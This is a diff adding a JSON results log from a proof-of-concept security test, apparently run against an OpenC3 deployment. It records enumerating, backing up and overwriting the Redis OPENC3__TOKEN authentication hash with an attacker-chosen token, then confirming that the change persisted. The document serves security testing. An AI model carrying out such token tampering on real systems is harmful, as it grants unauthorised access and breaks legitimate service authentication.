@@ -1,0 +1,53 @@
+{
+  "poc_id": "POC-14",
+  "finding_id": "C-09",
+  "name": "OPENC3__TOKEN permanent key tampering",
+  "mitre": [
+    "T1565.001",
+    "T1556",
+    "T1098"
+  ],
+  "sparta": [
+    "PER-0002.06",
+    "IA-0007.02"
+  ],
+  "started": "2026-05-04T18:11:36.929912",
+  "fake_token_prefix": "poc14_RhrwLwHF3o",
+  "found_keys": [
+    "OPENC3__TOKEN"
+  ],
+  "backup_keys": [
+    "OPENC3__TOKEN"
+  ],
+  "tampered": {
+    "OPENC3__TOKEN": {
+      "old": "$argon2id$v=19$m=65536,t=3,p=4$jTW3fPozKkEcYL9659YPsQ$34ePfAyAgghoZWe3tdESnxu3drnueXlo/9IZ2hOzkd8",
+      "new": "poc14_RhrwLwHF3oFzepHcdC2F2W56PsvccIJQ1G_1W80wHt0_OPENC3__TOKEN"
+    }
+  },
+  "success": true,
+  "log": [
+    "[2026-05-04 18:11:36.929] POC-14 (C-09) — Redis OPENC3__TOKEN tampering",
+    "[2026-05-04 18:11:36.930] ============================================================",
+    "[2026-05-04 18:11:36.930] PHASE A — Enumerate auth keys",
+    "[2026-05-04 18:11:36.930] ============================================================",
+    "[2026-05-04 18:11:36.931]   [string] OPENC3__TOKEN = $argon2id$v=19$m=65536,t=3,p=4$jTW3fPozKkEcYL9659YPsQ$34ePfAyAgghoZWe3tdESnxu3dr",
+    "[2026-05-04 18:11:36.931] \n============================================================",
+    "[2026-05-04 18:11:36.931] PHASE B — Backup original values",
+    "[2026-05-04 18:11:36.931] ============================================================",
+    "[2026-05-04 18:11:36.931] [+] backup  OPENC3__TOKEN -> poc14:backup:OPENC3__TOKEN",
+    "[2026-05-04 18:11:36.931] \n============================================================",
+    "[2026-05-04 18:11:36.931] PHASE C — Tamper auth tokens",
+    "[2026-05-04 18:11:36.931] ============================================================",
+    "[2026-05-04 18:11:36.931] [+] SET OPENC3__TOKEN",
+    "[2026-05-04 18:11:36.931]     old = $argon2id$v=19$m=65536,t=3,p=4$jTW3fPozKkEcYL9659YPsQ$34ePfA",
+    "[2026-05-04 18:11:36.931]     new = poc14_RhrwLwHF3oFzepHcdC2F2W56PsvccIJQ1G_1W80wHt0_OPENC3__TO",
+    "[2026-05-04 18:11:36.931] \n[impact] All inter-service API calls will now fail because",
+    "[2026-05-04 18:11:36.931]   the running containers cache the old token. New calls from",
+    "[2026-05-04 18:11:36.931]   attacker using the NEW token will be accepted.",
+    "[2026-05-04 18:11:36.931] \n============================================================",
+    "[2026-05-04 18:11:36.931] PHASE D — Verify tampering persisted",
+    "[2026-05-04 18:11:36.931] ============================================================",
+    "[2026-05-04 18:11:36.931] [OK] OPENC3__TOKEN = poc14_RhrwLwHF3oFzepHcdC2F2W56PsvccIJQ1G_1W80wHt0_OPENC3__TO"
+  ]
+}
